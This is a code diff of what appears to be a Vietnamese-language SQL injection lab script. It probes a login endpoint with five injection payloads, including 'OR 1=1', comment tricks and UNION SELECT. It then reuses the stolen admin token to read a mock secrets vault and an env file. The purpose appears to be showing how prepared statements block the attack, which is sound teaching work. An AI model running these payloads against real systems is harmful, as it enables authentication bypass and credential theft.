@@ -200,45 +200,133 @@ function logL7IpBan(res) {
 }
 
 // ----------------------------------------------------------------------------
-// KỊCH BẢN 1: SQL INJECTION
+// KỊCH BẢN 1: SQL INJECTION (CHUỖI XÁC MINH 7 BƯỚC)
 // ----------------------------------------------------------------------------
+const SQLI_VERIFICATION_PROBES = [
+  { index: 1, label: 'numeric_or', username: '1 OR 1=1', password: 'probe_1_password' },
+  { index: 2, label: 'dquote_hash', username: 'admin" #', password: 'probe_2_password' },
+  { index: 3, label: 'squote_hash', username: "admin' #", password: 'probe_3_password' },
+  { index: 4, label: 'union_3col', username: "' UNION SELECT 1,2,3 --", password: 'probe_4_password' },
+  { index: 5, label: 'sqlite_dash_comment', username: "admin' --", password: 'probe_5_password' },
+];
+
 async function attackSqli(target) {
-  console.log(`\n${C.bold}${C.blue}▶ [KỊCH BẢN 1] SQL INJECTION (BYPASS ĐĂNG NHẬP)${C.reset}`);
-  console.log(`${C.dim}  Mục tiêu: POST /api/auth/login với payload username = "admin' --"${C.reset}`);
-  console.log(`${C.dim}  Mục đích: Biến vế mật khẩu thành comment SQL, chiếm quyền Admin không cần mật khẩu${C.reset}`);
+  console.log(`\n${C.bold}${C.blue}▶ [KỊCH BẢN 1] SQL INJECTION — CHUỖI XÁC MINH 7 BƯỚC${C.reset}`);
+  console.log(`${C.dim}  Step 0: GET /api/admin/vault (không token) → Probes #1–#5 (400ms) → Profile & Vault${C.reset}`);
 
-  const payload = {
-    username: "admin' --",
-    password: "random_password_bypass_attempt",
-  };
-
-  const res = await sendRequest(target, '/api/auth/login', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify(payload),
-  });
-
-  if (isL7IpBanResponse(res)) {
-    return logL7IpBan(res);
+  // Step 0: Baseline vault lock check
+  const step0 = await sendRequest(target, '/api/admin/vault');
+  if (isL7IpBanResponse(step0)) {
+    return { ...logL7IpBan(step0), vaultAccessed: false, baselineLocked401: false };
   }
-  if (res.status === 200 && res.body?.access_token) {
-    console.log(`  ${C.bgRed}${C.white} KHAI THÁC THÀNH CÔNG (VULNERABLE) ${C.reset}`);
-    console.log(`  • Mã phản hồi: ${C.green}HTTP 200 OK${C.reset} (${res.latency}ms)`);
-    console.log(`  • Chế độ máy chủ: ${C.yellow}${res.body.defense_mode || 'VULNERABLE_RAW_SQL'}${C.reset}`);
-    console.log(`  • Tài khoản chiếm được: ${C.bold}${res.body.user?.username}${C.reset} (Role: ${res.body.user?.role})`);
-    console.log(`  • JWT Token cấp phát: ${C.dim}${res.body.access_token.substring(0, 32)}...${C.reset}`);
-    console.log(`  ${C.red}→ Hệ thống ghép chuỗi SQL thô, bypass xác thực hoàn toàn!${C.reset}`);
-    return { success: true, bypassed: true, status: res.status };
-  } else if (res.status === 401) {
-    console.log(`  ${C.bgGreen}${C.white} PHÒNG THỦ THÀNH CÔNG (BLOCKED) ${C.reset}`);
-    console.log(`  • Mã phản hồi: ${C.yellow}HTTP 401 Unauthorized${C.reset} (${res.latency}ms)`);
-    console.log(`  • Thông báo từ chối: "${res.body?.message || 'Unauthorized'}"`);
-    console.log(`  ${C.green}→ Khiên Anti-SQLi BẬT: Truy vấn dùng Prepared Statement (?) ngăn chặn SQLi tuyệt đối!${C.reset}`);
-    return { success: true, bypassed: false, status: res.status };
-  } else {
-    console.log(`  ${C.red}✖ Lỗi không mong đợi: HTTP ${res.status} - ${res.error || res.rawText}${C.reset}`);
-    return { success: false, error: res.error, status: res.status };
+  const baselineLocked401 = step0.status === 401;
+  console.log(
+    `  [Step 0] GET /api/admin/vault (no token) → HTTP ${step0.status} (${step0.latency}ms) ${
+      baselineLocked401 ? C.green + '[LOCKED 401]' : C.yellow + '[NOT 401]'
+    }${C.reset}`,
+  );
+  if (step0.status === 0) {
+    console.log(`  ${C.red}✖ Không thể kết nối tới Target: ${step0.error}${C.reset}`);
+    return { success: false, bypassed: false, status: 0, error: step0.error, vaultAccessed: false, baselineLocked401: false };
   }
+
+  let stolenToken = null;
+  let lastStatus = step0.status;
+  let sqlErrCount = 0;
+
+  for (let i = 0; i < SQLI_VERIFICATION_PROBES.length; i++) {
+    if (i > 0) {
+      await new Promise((r) => setTimeout(r, 400));
+    }
+    const probe = SQLI_VERIFICATION_PROBES[i];
+    const res = await sendRequest(target, '/api/auth/login', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ username: probe.username, password: probe.password }),
+    });
+    lastStatus = res.status;
+
+    if (isL7IpBanResponse(res)) {
+      console.log(`  [Probe #${probe.index}] ${probe.label} ("${probe.username}") → ${C.magenta}IP_BANNED (403)${C.reset}`);
+      return { ...logL7IpBan(res), vaultAccessed: false, baselineLocked401 };
+    }
+
+    const msg = String(res.body?.message || '');
+    if (res.status === 200 && res.body?.access_token) {
+      stolenToken = res.body.access_token;
+      console.log(`  [Probe #${probe.index}] ${probe.label} ("${probe.username}") → ${C.red}${C.bold}BYPASSED (200 OK)${C.reset} (${res.latency}ms)`);
+      break;
+    } else if (res.status === 429) {
+      console.log(`  [Probe #${probe.index}] ${probe.label} ("${probe.username}") → ${C.yellow}RATE_LIMITED (429)${C.reset} (${res.latency}ms)`);
+    } else if (res.status === 401 && /lỗi cú pháp|syntax/i.test(msg)) {
+      sqlErrCount++;
+      console.log(`  [Probe #${probe.index}] ${probe.label} ("${probe.username}") → ${C.yellow}SQL_ERR (401)${C.reset} (${res.latency}ms) — "${msg}"`);
+    } else if (res.status === 401) {
+      const tag = probe.index <= 2 ? 'MISS' : 'BLOCKED';
+      const color = probe.index <= 2 ? C.dim : C.green;
+      console.log(`  [Probe #${probe.index}] ${probe.label} ("${probe.username}") → ${color}${tag} (401)${C.reset} (${res.latency}ms)`);
+    } else {
+      console.log(`  [Probe #${probe.index}] ${probe.label} ("${probe.username}") → ${C.red}ERROR (${res.status})${C.reset} ${res.error || msg}`);
+    }
+  }
+
+  if (stolenToken) {
+    const authHeaders = { Authorization: `Bearer ${stolenToken}` };
+    const step6 = await sendRequest(target, '/api/auth/profile', { headers: authHeaders });
+    const role = step6.body?.user?.role;
+    const profileVerified = step6.status === 200 && role === 'admin';
+    console.log(
+      `  [Step 6] GET /api/auth/profile → HTTP ${step6.status} (${step6.latency}ms) ${
+        profileVerified ? C.red + '[ADMIN VERIFIED]' : C.yellow + '[UNVERIFIED]'
+      }${C.reset}`,
+    );
+
+    const step7 = await sendRequest(target, '/api/admin/vault', { headers: authHeaders });
+    const vaultAccessed = step7.status === 200 && step7.body?.status === 'success';
+    console.log(
+      `  [Step 7] GET /api/admin/vault → HTTP ${step7.status} (${step7.latency}ms) ${
+        vaultAccessed ? C.red + '[VAULT ACCESSED]' : C.yellow + '[DENIED]'
+      }${C.reset}`,
+    );
+
+    if (vaultAccessed) {
+      const step7b = await sendRequest(target, '/api/admin/vault/env-file', { headers: authHeaders });
+      if (step7b.status === 200) {
+        const disp = step7b.headers?.get?.('content-disposition') || '';
+        const fnMatch = disp.match(/filename="?([^";]+)"?/i);
+        const filename = fnMatch?.[1]?.trim() || 'lab-db-mock.env';
+        const bytes = Buffer.byteLength(step7b.rawText || '', 'utf8');
+        console.log(
+          `  [Step 7b] GET /api/admin/vault/env-file -> HTTP 200 (${filename}, ${bytes} bytes)`,
+        );
+      }
+    }
+
+    console.log(`  ${C.bgRed}${C.white} KHAI THÁC THÀNH CÔNG (PROVEN_ADMIN_BYPASS) ${C.reset}`);
+    if (vaultAccessed && step7.body?.mock_db_env?.raw_preview) {
+      const rawPreview = String(step7.body.mock_db_env.raw_preview);
+      const lines = rawPreview.split(/\r?\n/);
+      console.log(`  • Vault preview (mock_db_env):`);
+      for (const line of lines) {
+        if (line.includes('LAB_VERIFICATION_TOKEN')) {
+          console.log(`      ${C.yellow}${C.bold}${line}${C.reset}`);
+        } else {
+          console.log(`      ${C.dim}${line}${C.reset}`);
+        }
+      }
+    }
+    return { success: true, bypassed: true, status: 200, vaultAccessed, baselineLocked401 };
+  }
+
+  if (lastStatus === 401 || lastStatus === 429) {
+    console.log(`  ${C.bgGreen}${C.white} PHÒNG THỦ THÀNH CÔNG (BLOCKED_BY_SHIELD) ${C.reset}`);
+    console.log(`  • SQL syntax errors: ${sqlErrCount} | Vault: LOCKED`);
+    console.log(`  ${C.green}→ Khiên Anti-SQLi BẬT: Prepared Statement (?) chặn đứng chuỗi 5 probe!${C.reset}`);
+    return { success: true, bypassed: false, status: lastStatus, vaultAccessed: false, baselineLocked401 };
+  }
+
+  console.log(`  ${C.red}✖ Kết quả không xác định: HTTP ${lastStatus}${C.reset}`);
+  return { success: false, bypassed: false, status: lastStatus, vaultAccessed: false, baselineLocked401 };
 }
 
 // ----------------------------------------------------------------------------
